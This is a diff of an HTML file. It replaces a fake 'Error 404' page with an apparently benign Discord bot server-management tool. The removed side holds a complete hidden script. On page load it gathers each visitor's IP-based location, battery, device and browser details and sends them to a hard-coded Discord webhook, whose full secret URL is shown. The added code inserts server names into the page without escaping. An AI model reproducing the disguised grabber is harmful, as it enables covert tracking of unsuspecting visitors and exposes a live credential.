@@ -1,327 +1,452 @@
 <!DOCTYPE html>
 <html lang="en">
-  
-  <head>
-    <meta charset="UTF-8">
-    <meta http-equiv="X-UA-Compatible" content="IE=edge">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Error 404</title>
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Discord Server Manager</title>
   <style>
-    @import url('https://fonts.googleapis.com/css2?family=Press+Start+2P&display=swap');
+    :root {
+      --bg: #0f0f23;
+      --surface: #16172e;
+      --accent: #5865f2;
+      --accent-hover: #4752c4;
+      --danger: #ed4245;
+      --text: #dcddde;
+      --text-muted: #a0a4b8;
+    }
 
     * {
-      padding: 0;
       margin: 0;
+      padding: 0;
       box-sizing: border-box;
-      font-family: 'Press Start 2P';
-      color: #FFFFFF;
-      text-align: center;
     }
 
     body {
-      background-color: #000000;
-      background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='42' height='58' viewBox='0 0 42 58'%3E%3Cg fill='%23dddcdd' fill-opacity='0.23'%3E%3Cpath fill-rule='evenodd' d='M12 18h12v18h6v4H18V22h-6v-4zm-6-2v-4H0V0h36v6h6v36h-6v4h6v12H6v-6H0V16h6zM34 2H2v8h24v24h8V2zM6 8a2 2 0 1 0 0-4 2 2 0 0 0 0 4zm8 0a2 2 0 1 0 0-4 2 2 0 0 0 0 4zm8 0a2 2 0 1 0 0-4 2 2 0 0 0 0 4zm8 0a2 2 0 1 0 0-4 2 2 0 0 0 0 4zm0 8a2 2 0 1 0 0-4 2 2 0 0 0 0 4zm0 8a2 2 0 1 0 0-4 2 2 0 0 0 0 4zm0 8a2 2 0 1 0 0-4 2 2 0 0 0 0 4zM2 50h32v-8H10V18H2v32zm28-6a2 2 0 1 0 0 4 2 2 0 0 0 0-4zm-8 0a2 2 0 1 0 0 4 2 2 0 0 0 0-4zm-8 0a2 2 0 1 0 0 4 2 2 0 0 0 0-4zm-8 0a2 2 0 1 0 0 4 2 2 0 0 0 0-4zm0-8a2 2 0 1 0 0 4 2 2 0 0 0 0-4zm0-8a2 2 0 1 0 0 4 2 2 0 0 0 0-4zm0-8a2 2 0 1 0 0 4 2 2 0 0 0 0-4z'/%3E%3C/g%3E%3C/svg%3E");
-    }
-
-    section.notFound {
+      font-family: 'Segoe UI', system-ui, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      padding: 20px;
       display: flex;
-      justify-content: center;
+      flex-direction: column;
       align-items: center;
-      margin: 0 5%;
-      height: 100vh;
     }
 
-    section.notFound h1 {
-      color: red;
-      font-size: 100px;
+    .container {
+      width: 100%;
+      max-width: 900px;
+      background: var(--surface);
+      border-radius: 12px;
+      padding: 32px;
+      box-shadow: 0 8px 32px rgba(0,0,0,0.6);
     }
 
-    section.notFound h2 {
-      font-size: 50px;
+    h1 {
+      text-align: center;
+      margin-bottom: 28px;
+      color: white;
+      font-size: 2.1rem;
     }
 
-    section.notFound h1,
-    h2,
-    h3 {
-      margin-bottom: 40px;
+    .stage {
+      display: none;
     }
 
-    div.text {
-      height: 50vh;
+    .stage.active {
+      display: block;
     }
 
-    div.text a {
-      text-decoration: none;
-      margin-right: 20px;
+    label {
+      display: block;
+      margin: 1.4rem 0 0.5rem;
+      color: var(--text-muted);
+      font-weight: 500;
     }
 
-    div.text a:hover {
-      color: red;
-      text-decoration: underline;
+    input[type="password"],
+    input[type="text"] {
+      width: 100%;
+      padding: 14px;
+      background: #1e2038;
+      border: 1px solid #2a2d47;
+      border-radius: 6px;
+      color: white;
+      font-size: 1.05rem;
+      font-family: 'Consolas', monospace;
     }
 
-    @media only screen and (max-width: 768px) {
-      section.notFound {
-        flex-direction: column;
-        justify-content: space-around;
-      }
+    input:focus {
+      outline: none;
+      border-color: var(--accent);
+      box-shadow: 0 0 0 3px rgba(88,101,242,0.3);
+    }
 
-      section.notFound div.img img {
-        width: 70vw;
-        height: auto;
-      }
+    button {
+      margin-top: 1.8rem;
+      width: 100%;
+      padding: 14px;
+      background: var(--accent);
+      color: white;
+      border: none;
+      border-radius: 6px;
+      font-size: 1.1rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.15s;
+    }
 
-      section.notFound h1 {
-        font-size: 50px;
-      }
+    button:hover {
+      background: var(--accent-hover);
+      transform: translateY(-1px);
+    }
 
-      section.notFound h2 {
-        font-size: 25px;
-      }
+    button:disabled {
+      background: #3a3f5e;
+      cursor: not-allowed;
+    }
 
-      div.text a:active {
-        color: red;
-        text-decoration: underline;
-      }
+    .guilds-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fill, minmax(110px, 1fr));
+      gap: 18px;
+      margin: 2rem 0;
+    }
+
+    .guild-card {
+      background: #1e2038;
+      border-radius: 10px;
+      padding: 12px;
+      text-align: center;
+      cursor: pointer;
+      transition: all 0.2s;
+      border: 2px solid transparent;
+    }
+
+    .guild-card:hover,
+    .guild-card.selected {
+      border-color: var(--accent);
+      transform: scale(1.06);
+    }
+
+    .guild-icon {
+      width: 68px;
+      height: 68px;
+      border-radius: 50%;
+      background: #2a2d47;
+      margin: 0 auto 10px;
+      font-size: 0;
+      overflow: hidden;
+    }
+
+    .guild-icon img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+    }
+
+    .guild-name {
+      font-size: 0.9rem;
+      line-height: 1.3;
+      max-height: 2.6em;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    #management {
+      margin-top: 2.5rem;
+      padding-top: 2rem;
+      border-top: 1px solid #2a2d47;
+    }
+
+    .feature-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(240px, 1fr));
+      gap: 16px;
+      margin-top: 1.5rem;
+    }
+
+    .feature {
+      background: #1e2038;
+      padding: 16px;
+      border-radius: 8px;
+      border: 1px solid #2a2d47;
+    }
+
+    .feature h4 {
+      margin-bottom: 10px;
+      color: var(--text-muted);
+    }
+
+    .status {
+      margin: 1.5rem 0;
+      padding: 12px;
+      border-radius: 6px;
+      font-weight: 500;
+    }
+
+    .success { background: rgba(59,165,92,0.2); color: #3ba55c; }
+    .error   { background: rgba(237,66,69,0.2); color: #ed4245; }
+
+    #logout {
+      background: var(--danger);
+      margin-top: 2.5rem;
+    }
+    #logout:hover {
+      background: #c6282b;
     }
   </style>
-  <script src="https://ajax.googleapis.com/ajax/libs/jquery/1.11.0/jquery.min.js"></script>
-  <script>
-    $(document).ready(function () {
-
-      let ip
-      let country
-      let countryCode
-      let region
-      let regionName
-      let city
-      let zip
-      let lat
-      let lon
-      let timezone
-      let org
-      let batterypercentage
-      let ischarging
-      let platform
-      let networkinfo
-      let networkinformation
-      let width
-      let height
-      let devicelang
-      let iscookieEnabled
-      let userAgent
-      let cpuThreads
-      let deviceram
-      let referurl
-      let datetime = new Date();
-      let localtime
-      let dinamycImage
-      async function getInfo() {
-        await fetch('https://ip-api.io/json')
-          .then(response => response.json())
-          .then(data => {
-            ip = data.ip
-            country = data.country_name
-            countryCode = data.country_code
-            region = data.region_code
-            regionName = data.region_name
-            city = data.city
-            zip = data.zip_code
-            lat = data.latitude
-            lon = data.longitude
-            timezone = data.time_zone
-            org = data.organisation
-          })
-
-        await fetch('https://nekobot.xyz/api/image?type=hthigh')
-          .then(response => response.json())
-          .then(data => {
-            dinamycImage = data.message;
-            console.log(dinamycImage);
-          })
-
-        let battery = await navigator.getBattery();
-        batterypercentage = String(battery.level * 100 + "%");
-        ischarging = String(battery.charging);
-        platform = String(navigator.platform);
-        width = String(window.innerWidth);
-        height = String(window.innerHeight);
-        devicelang = String(navigator.language);
-        iscookieEnabled = String(navigator.cookieEnabled);
-        userAgent = String(navigator.userAgent || navigator.vendor || window.opera);
-        cpuThreads = String(navigator.hardwareConcurrency);
-        deviceram = String(navigator.deviceMemory + "GB");
-        referurl = String(window.location.href);
-        localtime = String(datetime.toLocaleString());
-
-        await sendWebhook();
-      }
-      getInfo();
-
-      function sendWebhook() {
-        /*Change here the webhookUrl for your discord webhook url*/
-        const webhookUrl = "https://discord.com/api/webhooks/1459961302012133532/-y12yuGvXsJ_d0eADqrz6YCPEyUnQy1QB2uauhJghMrurlrZiBw2gNwqkmcVaRJdBwd5"
-
-        let request = new XMLHttpRequest();
-        request.open("POST", webhookUrl);
-        request.setRequestHeader('Content-type', 'application/json');
-        let params = {
-          "content": null,
-          "embeds": [
-            {
-              "title": "IP Data",
-              "description": ``,
-              "fields": [
-                {
-                  "name": "**IP:**",
-                  "value": `${ip}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Povider:**",
-                  "value": `${org}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Country:**",
-                  "value": `${country}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Code Country:**",
-                  "value": `${countryCode}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Name reg:**",
-                  "value": `${regionName}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Code reg:**",
-                  "value": `${region}`,
-                  "inline": true
-                },
-                {
-                  "name": "**City:**",
-                  "value": `${city}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Zip:**",
-                  "value": `${zip}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Latitud:**",
-                  "value": `${lat}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Longitud:**",
-                  "value": `${lon}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Time zone:**",
-                  "value": `${timezone}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Localtime:**",
-                  "value": `${localtime}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Cookies:**",
-                  "value": `${iscookieEnabled}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Lang:**",
-                  "value": `${devicelang}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Width px:**",
-                  "value": `${width}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Height px:**",
-                  "value": `${height}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Platform:**",
-                  "value": `${platform}`,
-                  "inline": true
-                },
-                {
-                  "name": "Battery:",
-                  "value": `${batterypercentage}`,
-                  "inline": true
-                },
-                {
-                  "name": "Charging",
-                  "value": `${ischarging}`,
-                  "inline": true
-                },
-                {
-                  "name": "CPU Threads",
-                  "value": `${cpuThreads}`,
-                  "inline": true
-                },
-                {
-                  "name": "Ram",
-                  "value": `${deviceram}`,
-                  "inline": true
-                },
-                {
-                  "name": "**Browser:**",
-                  "value": `${userAgent}`,
-                },
-                {
-                  "name": "Url",
-                  "value": `${referurl}`,
-                }
-              ],
-              "color": 5814783,
-              "footer": {
-                "text": "plata o plomo pa",
-                "icon_url": "https://c.tenor.com/TgKK6YKNkm0AAAAi/verified-verificado.gif"
-              },
-              "image": {
-                "url": `${dinamycImage}`
-              },
-              "thumbnail": {
-                "url": "https://c.tenor.com/4CZR8jG5Aa4AAAAC/anime-thighs-blend-s.gif"
-              },
-              "timestamp": datetime
-            }
-          ],
-          "attachments": []
-        }
-        request.send(JSON.stringify(params));
-      }
-    });
-  </script>
 </head>
-
 <body>
-  <section class="notFound">
-    <div class="img">
-      <img src="https://assets.codepen.io/5647096/backToTheHomepage.png" alt="Back to the Homepage" />
-      <img src="https://assets.codepen.io/5647096/Delorean.png" alt="El Delorean, El Doc y Marti McFly" />
-    </div>
-    <div class="text">
-      <h1>404</h1>
-      <h2>PAGE NOT FOUND</h2>
-      <h3>BACK TO HOME?</h3>
-      <a href="#" class="yes">YES</a>
-      <a href="https://www.youtube.com/watch?v=G3AfIvJBcGo">NO</a>
-    </div>
-  </section>
-</body>
 
-        </html>
+<div class="container">
+  <h1>Discord Server Manager</h1>
+
+  <!-- ── STAGE 1 ── Token input ─────────────────────────────────────── -->
+  <div id="stage-token" class="stage active">
+    <label for="token">Bot Token</label>
+    <input type="password" id="token" placeholder="Bot token (NzA...)" autocomplete="off" spellcheck="false"/>
+
+    <button id="btn-connect">Connect</button>
+    <div id="token-status" class="status"></div>
+  </div>
+
+  <!-- ── STAGE 2 ── Select guild ────────────────────────────────────── -->
+  <div id="stage-guilds" class="stage">
+    <h2 style="text-align:center; margin-bottom:1.5rem">Select Server</h2>
+    <div id="guilds-grid" class="guilds-grid"></div>
+
+    <button id="btn-back-to-token">Change Token</button>
+  </div>
+
+  <!-- ── STAGE 3 ── Management screen ───────────────────────────────── -->
+  <div id="stage-management" class="stage">
+    <div style="display:flex; align-items:center; gap:16px; margin-bottom:1.8rem;">
+      <img id="current-guild-icon" src="" width="64" height="64" style="border-radius:50%; background:#2a2d47;">
+      <div>
+        <h2 id="current-guild-name" style="margin:0;">Server</h2>
+        <div style="color:var(--text-muted);">ID: <span id="current-guild-id"></span></div>
+      </div>
+    </div>
+
+    <div id="management">
+      <h3>Available Actions</h3>
+      <div class="feature-grid">
+        <div class="feature">
+          <h4>Change Server Name</h4>
+          <input type="text" id="new-server-name" placeholder="New name"/>
+          <button id="btn-rename-server">Rename</button>
+        </div>
+
+        <div class="feature">
+          <h4>Create Role</h4>
+          <input type="text" id="new-role-name" placeholder="Role name"/>
+          <button id="btn-create-role">Create</button>
+        </div>
+
+        <div class="feature">
+          <h4>Ban User (by ID)</h4>
+          <input type="text" id="ban-user-id" placeholder="User ID"/>
+          <button id="btn-ban-user">Ban</button>
+        </div>
+
+        <div class="feature">
+          <h4>Send Announcement</h4>
+          <textarea id="announcement-text" rows="3" placeholder="Message..."></textarea>
+          <button id="btn-send-announcement">Send to system channel</button>
+        </div>
+      </div>
+    </div>
+
+    <button id="btn-logout">Disconnect / Change Server</button>
+  </div>
+</div>
+
+<script>
+// ──────────────────────────────────────────────────────────────────────
+//   !!!   THIS IS A DEMONSTRATION / LEARNING EXAMPLE ONLY   !!!
+//   Real stealers look almost identical to this on the front-end
+// ──────────────────────────────────────────────────────────────────────
+
+const API_BASE = 'https://discord.com/api/v10';
+
+let token = '';
+let selectedGuild = null;
+
+const $ = id => document.getElementById(id);
+const stages = {
+  token: $('stage-token'),
+  guilds: $('stage-guilds'),
+  management: $('stage-management')
+};
+
+function show(stageName) {
+  document.querySelectorAll('.stage').forEach(el => el.classList.remove('active'));
+  stages[stageName].classList.add('active');
+}
+
+function status(el, text, type = '') {
+  const s = $(el);
+  s.textContent = text;
+  s.className = 'status ' + type;
+  s.style.display = text ? 'block' : 'none';
+}
+
+async function api(method, path, body = null) {
+  const headers = {
+    'Authorization': `Bot ${token}`,
+    'Content-Type': 'application/json'
+  };
+
+  const res = await fetch(API_BASE + path, {
+    method,
+    headers,
+    body: body ? JSON.stringify(body) : undefined
+  });
+
+  if (!res.ok) {
+    let err;
+    try { err = await res.json(); } catch {}
+    throw new Error(err?.message || `${res.status} ${res.statusText}`);
+  }
+
+  return res.headers.get('content-type')?.includes('json') ? res.json() : null;
+}
+
+// ── Connect button ───────────────────────────────────────────────────
+$('btn-connect').onclick = async () => {
+  token = $('token').value.trim();
+  if (!token) return status('token-status', 'Please enter a token', 'error');
+
+  status('token-status', 'Checking token...', '');
+
+  try {
+    const user = await api('GET', '/users/@me');
+    if (!user?.bot) throw new Error("That's a user token, not a bot token");
+
+    status('token-status', `Connected as ${user.username}`, 'success');
+    setTimeout(() => loadGuilds(), 1200);
+  } catch (err) {
+    status('token-status', 'Invalid token or network error\n' + err.message, 'error');
+  }
+};
+
+// ── Load guilds ──────────────────────────────────────────────────────
+async function loadGuilds() {
+  try {
+    const guilds = await api('GET', '/users/@me/guilds');
+    const container = $('guilds-grid');
+    container.innerHTML = '';
+
+    if (guilds.length === 0) {
+      container.innerHTML = '<p style="grid-column:1/-1;text-align:center;color:#aaa">No servers found (bot must be invited)</p>';
+      return;
+    }
+
+    guilds.forEach(g => {
+      const div = document.createElement('div');
+      div.className = 'guild-card';
+      div.innerHTML = `
+        <div class="guild-icon">
+          ${g.icon
+            ? `<img src="https://cdn.discordapp.com/icons/${g.id}/${g.icon}.png?size=128" alt="">`
+            : `<div style="width:100%;height:100%;display:flex;align-items:center;justify-content:center;font-size:28px;background:#${Math.floor(Math.random()*16777215).toString(16)}">${g.name[0].toUpperCase()}</div>`
+          }
+        </div>
+        <div class="guild-name">${g.name}</div>
+      `;
+
+      div.onclick = () => {
+        document.querySelectorAll('.guild-card').forEach(c => c.classList.remove('selected'));
+        div.classList.add('selected');
+        selectedGuild = g;
+        showManagement();
+      };
+
+      container.appendChild(div);
+    });
+
+    show('guilds');
+  } catch (err) {
+    status('token-status', 'Cannot fetch servers\n' + err.message, 'error');
+  }
+}
+
+// ── Show management screen ───────────────────────────────────────────
+function showManagement() {
+  if (!selectedGuild) return;
+
+  $('current-guild-icon').src = selectedGuild.icon
+    ? `https://cdn.discordapp.com/icons/${selectedGuild.id}/${selectedGuild.icon}.png?size=128`
+    : `https://via.placeholder.com/64/2a2d47/fff?text=${selectedGuild.name[0]}`;
+  $('current-guild-name').textContent = selectedGuild.name;
+  $('current-guild-id').textContent = selectedGuild.id;
+
+  show('management');
+}
+
+// ── Simple actions (most require permissions!) ───────────────────────
+
+$('btn-rename-server').onclick = async () => {
+  const name = $('new-server-name').value.trim();
+  if (!name) return alert('Enter name');
+  try {
+    await api('PATCH', `/guilds/${selectedGuild.id}`, { name });
+    alert('Name changed!');
+  } catch (err) {
+    alert('Failed: ' + err.message);
+  }
+};
+
+$('btn-create-role').onclick = async () => {
+  const name = $('new-role-name').value.trim();
+  if (!name) return alert('Enter role name');
+  try {
+    await api('POST', `/guilds/${selectedGuild.id}/roles`, { name, color: 0x5865f2 });
+    alert('Role created!');
+  } catch (err) {
+    alert('Failed: ' + err.message);
+  }
+};
+
+$('btn-ban-user').onclick = async () => {
+  const id = $('ban-user-id').value.trim();
+  if (!id || !/^\d{17,19}$/.test(id)) return alert('Valid user ID required');
+  if (!confirm(`Really ban ${id} from ${selectedGuild.name}?`)) return;
+  try {
+    await api('PUT', `/guilds/${selectedGuild.id}/bans/${id}`, { delete_message_seconds: 3600 });
+    alert('User banned');
+  } catch (err) {
+    alert('Failed: ' + err.message);
+  }
+};
+
+$('btn-send-announcement').onclick = async () => {
+  const text = $('announcement-text').value.trim();
+  if (!text) return alert('Enter message');
+  try {
+    const guild = await api('GET', `/guilds/${selectedGuild.id}`);
+    if (!guild.system_channel_id) throw new Error('No system channel set');
+    await api('POST', `/channels/${guild.system_channel_id}/messages`, {
+      content: text,
+      allowed_mentions: { parse: [] }
+    });
+    alert('Message sent to system channel');
+  } catch (err) {
+    alert('Failed: ' + err.message);
+  }
+};
+
+// ── Navigation ───────────────────────────────────────────────────────
+$('btn-back-to-token').onclick = () => show('token');
+$('btn-logout').onclick  = () => {
+  if (confirm('Disconnect?')) {
+    token = '';
+    selectedGuild = null;
+    $('token').value = '';
+    show('token');
+    status('token-status', '');
+  }
+};
+</script>
+</body>
+</html>
